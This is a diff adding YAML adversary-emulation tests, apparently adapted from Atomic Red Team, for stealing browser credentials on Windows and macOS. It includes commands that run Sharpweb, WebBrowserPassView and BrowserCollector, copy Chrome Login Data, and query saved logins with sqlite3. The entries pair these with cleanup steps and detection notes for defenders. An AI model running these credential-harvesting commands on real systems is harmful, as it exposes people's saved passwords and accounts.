+      art_name: WinPwn - PowerSharpPack - Sharpweb for Browser Credentials
+      changes: Invoke-Sharpweb.ps1 comes from the hash-pinned manifest (ART downloads it from the master branch at
+        run time); output is never stored; success checks the function loaded and ran.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: invoke-sharpweb
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:invoke-sharpweb}")
+        if (-not (Get-Command Invoke-Sharpweb -ErrorAction SilentlyContinue)) { Write-Error "Invoke-Sharpweb did not load (blocked?)"; exit 1 }
+        try { Invoke-Sharpweb -command "all" } catch { Write-Error $_; exit 1 }
+    success_criteria: Invoke-Sharpweb loads and runs.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Processes other than the browser reading browser credential stores (Chrome/Edge 'Login Data', Firefox
+        key4.db and logins.json, Safari cookies), seen as file reads in EDR telemetry or Sysmon 11 when copies are
+        made; DPAPI CryptUnprotectData calls (Microsoft-Windows-Crypto-DPAPI 16385) from unusual processes. AMSI and
+        4104 show PowerSharpPack loaders (large base64 assemblies).
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1555/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1555.003/T1555.003.yaml
+      - https://github.com/S3cur3Th1sSh1t/PowerSharpPack
+
+  - id: 5a964ca0-3dbe-4802-8a81-e72e971d8495
+    name: Chrome Login Data copied (macOS)
+    description: Copies Chrome's Login Data and Login Data For Account databases to /tmp, as macOS infostealers do.
+      The passwords inside are encrypted with a key in the user's keychain.
+    source:
+      type: art
+      art_guid: 124e13e5-d8a1-4378-a6ee-a53cd0c7e369
+      art_name: Simulating Access to Chrome Login Data - MacOS
+      changes: Skipped where Chrome has no profile; copies are named simtest; success checks the copy; cleanup is
+        verified.
+    platforms:
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: '[ -f "$HOME/Library/Application Support/Google/Chrome/Default/Login Data" ]'
+        shell: sh
+        description: Chrome has a Default profile with Login Data
+    execute:
+      shell: sh
+      command: |
+        cp "$HOME/Library/Application Support/Google/Chrome/Default/Login Data" "/tmp/simtest-T1555.003_Login Data" || exit 1
+        if [ -f "$HOME/Library/Application Support/Google/Chrome/Default/Login Data For Account" ]; then cp "$HOME/Library/Application Support/Google/Chrome/Default/Login Data For Account" "/tmp/simtest-T1555.003_Login Data For Account"; fi
+    success_criteria: Login Data is copied to /tmp.
+    cleanup:
+      shell: sh
+      command: rm -rf "/tmp/simtest-T1555.003_Login Data" "/tmp/simtest-T1555.003_Login Data For Account"
+      verify: '[ ! -e "/tmp/simtest-T1555.003_Login Data" ] && [ ! -e "/tmp/simtest-T1555.003_Login Data For Account"
+        ]'
+    analyst_notes:
+      triage: Processes other than the browser reading browser credential stores (Chrome/Edge 'Login Data', Firefox
+        key4.db and logins.json, Safari cookies), seen as file reads in EDR telemetry or Sysmon 11 when copies are
+        made; DPAPI CryptUnprotectData calls (Microsoft-Windows-Crypto-DPAPI 16385) from unusual processes.
+      false_positives: Backup and sync software, password managers importing from browsers, browser updaters.
+    references:
+      - https://attack.mitre.org/techniques/T1555/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1555.003/T1555.003.yaml
+
+  - id: da03e9b5-3c40-4285-8c5c-6e82735df65f
+    name: Browser passwords shown with NirSoft WebBrowserPassView
+    description: Starts NirSoft WebBrowserPassView, which decrypts and displays passwords saved in all browsers, and
+      closes it after four seconds. It shows them in a window and writes nothing.
+    source:
+      type: art
+      art_guid: e359627f-2d90-4320-ba5e-b0f878155bbe
+      art_name: WebBrowserPassView - Credentials from Browser
+      changes: WebBrowserPassView comes from the hash-pinned manifest; only the process the test started is closed
+        (ART stops every WebBrowserPassView by name); success checks it started and ran.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: webbrowserpassview
+    execute:
+      shell: powershell
+      command: |
+        $p = Start-Process "#{tool:webbrowserpassview}" -PassThru
+        Start-Sleep -Seconds 4
+        if ($p.HasExited -and $p.ExitCode -ne 0) { Write-Error "WebBrowserPassView exited early (blocked?)"; exit 1 }
+        Stop-Process -Id $p.Id -Force -ErrorAction SilentlyContinue
+    success_criteria: WebBrowserPassView starts and runs for four seconds.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Processes other than the browser reading browser credential stores (Chrome/Edge 'Login Data', Firefox
+        key4.db and logins.json, Safari cookies), seen as file reads in EDR telemetry or Sysmon 11 when copies are
+        made; DPAPI CryptUnprotectData calls (Microsoft-Windows-Crypto-DPAPI 16385) from unusual processes. NirSoft
+        tools are detected by name, hash and version info.
+      false_positives: IT staff recovering passwords.
+    references:
+      - https://attack.mitre.org/techniques/T1555/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1555.003/T1555.003.yaml
+
+  - id: cd97c7e0-1266-441e-9237-be22e30bb278
+    name: Browser credentials dumped with BrowserStealer (test Firefox database swapped in)
+    description: Puts ART's test Firefox key4.db and logins.json in place of the user's own, runs BrowserCollector,
+      then puts the user's real files back. The swap means BrowserCollector finds known test credentials, not the
+      user's. Firefox must be closed.
+    source:
+      type: art
+      art_guid: 6f2c5c87-a4d5-4898-9bd1-47a55ecaf1dd
+      art_name: BrowserStealer (Chrome / Firefox / Microsoft Edge)
+      changes: The user's real key4.db and logins.json are backed up first and restored, and the restore is checked
+        by hash (ART's cleanup copies a folder over the profile instead of the files, which leaves the real files
+        lost); tools and test files come from the hash-pinned manifest; skipped while Firefox is running; success
+        checks BrowserCollector ran.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: browsercollector
+      - tool: art-firefox-key4db
+      - tool: art-firefox-logins
+      - check: |
+          $p = (Get-ChildItem -Path "$env:APPDATA\Mozilla\Firefox\Profiles\*.default-release" -Directory -ErrorAction SilentlyContinue | Select-Object -First 1).FullName
+          if ($p -and (Test-Path "$p\key4.db")) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Firefox has a default-release profile with a key4.db (start Firefox once)
+      - check: if (Get-Process firefox -ErrorAction SilentlyContinue) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: Firefox is not running (it locks key4.db)
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        $ff = (Get-ChildItem -Path "$env:APPDATA\Mozilla\Firefox\Profiles\*.default-release" -Directory -ErrorAction SilentlyContinue | Select-Object -First 1).FullName
+        $bak = "$env:TEMP\simtest-ffbackup"
+        New-Item -ItemType Directory -Force -Path $bak | Out-Null
+        foreach ($f in "key4.db", "logins.json") { if (Test-Path "$ff\$f") { Copy-Item "$ff\$f" "$bak\$f" -Force; (Get-FileHash "$ff\$f").Hash | Set-Content "$bak\$f.sha256" } }
+        Set-Content "$bak\profile.txt" $ff
+        Copy-Item "#{tool:art-firefox-key4db}" "$ff\key4.db" -Force
+        Copy-Item "#{tool:art-firefox-logins}" "$ff\logins.json" -Force
+        ""|& "#{tool:browsercollector}"
+        if ($LASTEXITCODE -ne 0) { Write-Error "BrowserCollector failed (blocked?)"; exit 1 }
+    success_criteria: BrowserCollector runs against the test database and exits 0.
+    cleanup:
+      shell: powershell
+      command: |
+        $bak = "$env:TEMP\simtest-ffbackup"
+        if (-not (Test-Path "$bak\profile.txt")) { exit 0 }
+        $ff = (Get-Content "$bak\profile.txt").Trim()
+        foreach ($f in "key4.db", "logins.json") { if (Test-Path "$bak\$f") { Copy-Item "$bak\$f" "$ff\$f" -Force } else { Remove-Item "$ff\$f" -Force -ErrorAction SilentlyContinue } }
+      verify: |
+        $bak = "$env:TEMP\simtest-ffbackup"
+        if (-not (Test-Path "$bak\profile.txt")) { exit 0 }
+        $ff = (Get-Content "$bak\profile.txt").Trim()
+        foreach ($f in "key4.db", "logins.json") { if (Test-Path "$bak\$f.sha256") { if ((Get-FileHash "$ff\$f").Hash -ne (Get-Content "$bak\$f.sha256").Trim()) { exit 1 } } }
+        Remove-Item $bak -Recurse -Force
+        exit 0
+    analyst_notes:
+      triage: Processes other than the browser reading browser credential stores (Chrome/Edge 'Login Data', Firefox
+        key4.db and logins.json, Safari cookies), seen as file reads in EDR telemetry or Sysmon 11 when copies are
+        made; DPAPI CryptUnprotectData calls (Microsoft-Windows-Crypto-DPAPI 16385) from unusual processes.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1555/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1555.003/T1555.003.yaml
+      - https://github.com/SaulBerrenson/BrowserStealer
+
+  - id: 347e9ccf-19a0-4d80-add5-25880c6f2025
+    name: Chrome Login Data copied with esentutl
+    description: Copies Chrome's Login Data with esentutl /y, a built-in tool that can copy files another process
+      holds open.
+    source:
+      type: art
+      art_guid: 70422253-8198-4019-b617-6be401b49fce
+      art_name: Dump Chrome Login Data with esentutl
+      changes: Skipped where Chrome has no profile (ART installs Chrome); the copy's default name starts with simtest;
+        success checks the copy exists; cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      output_path:
+        description: Where the copy is written.
+        type: path
+        default: '%temp%\simtest-T1555.003_Login_Data.tmp'
+    dependencies:
+      - check: if (Test-Path "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Login Data") { exit 0 } else { exit
+          1 }
+        shell: powershell
+        description: Chrome is installed and its Default profile has a Login Data file (sign in to Chrome once)
+    execute:
+      shell: cmd
+      command: |
+        esentutl.exe /y "%LOCALAPPDATA%\Google\Chrome\User Data\Default\Login Data" /d "#{output_path}" || exit /b 1
+        if not exist "#{output_path}" exit /b 1
+    success_criteria: esentutl copies Login Data to output_path.
+    cleanup:
+      shell: cmd
+      command: |
+        del /q "#{output_path}" >nul 2>&1
+      verify: |
+        if exist "#{output_path}" exit /b 1
+        exit /b 0
+    analyst_notes:
+      triage: Processes other than the browser reading browser credential stores (Chrome/Edge 'Login Data', Firefox
+        key4.db and logins.json, Safari cookies), seen as file reads in EDR telemetry or Sysmon 11 when copies are
+        made; DPAPI CryptUnprotectData calls (Microsoft-Windows-Crypto-DPAPI 16385) from unusual processes. esentutl.exe
+        /y on browser databases.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1555/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1555.003/T1555.003.yaml
+
+  - id: 63337ec8-97a9-491d-9e08-c79af0411fa7
+    name: Chrome saved logins listed with sqlite3 (macOS)
+    description: Reads the site and user name columns of Chrome's saved logins directly from Login Data with sqlite3,
+      opened read-only so Chrome's lock does not matter. Passwords stay encrypted, but the list of sites and accounts
+      is sensitive, so output is not stored in reports.
+    source:
+      type: art
+      art_guid: 29d0c390-3cbc-4e4e-a52b-a1350ed836b7
+      art_name: Query Chrome Login Data In Place with sqlite3 - MacOS
+      changes: Skipped where Chrome has no profile (ART installs Chrome with Homebrew); the output file is user-only
+        and named simtest; output is never stored; success checks sqlite3 ran.
+    platforms:
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      chrome_profile:
+        description: Chrome profile folder.
+        type: string
+        default: Default
+      output_file:
+        description: Where the list is written.
+        type: path
+        default: /tmp/simtest-T1555.003_chrome_logins.txt
+    dependencies:
+      - check: '[ -f "$HOME/Library/Application Support/Google/Chrome/#{chrome_profile}/Login Data" ] && command -v
+          sqlite3 >/dev/null 2>&1'
+        shell: sh
+        description: Chrome has the profile and sqlite3 is installed
+    sensitive_output: true
+    execute:
+      shell: sh
+      command: |
+        umask 077
+        sqlite3 "file:$HOME/Library/Application Support/Google/Chrome/#{chrome_profile}/Login Data?immutable=1" "SELECT origin_url, username_value FROM logins;" > "#{output_file}" || exit 1
+        cat "#{output_file}"
+    success_criteria: sqlite3 reads the logins table.
+    cleanup:
+      shell: sh
+      command: rm -rf "#{output_file}"
+      verify: '[ ! -e "#{output_file}" ]'
+    analyst_notes:
+      triage: Processes other than the browser reading browser credential stores (Chrome/Edge 'Login Data', Firefox
+        key4.db and logins.json, Safari cookies), seen as file reads in EDR telemetry or Sysmon 11 when copies are
+        made; DPAPI CryptUnprotectData calls (Microsoft-Windows-Crypto-DPAPI 16385) from unusual processes. sqlite3
+        opening browser databases.
+      false_positives: Developers inspecting their own browser data.
+    references:
+      - https://attack.mitre.org/techniques/T1555/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1555.003/T1555.003.yaml
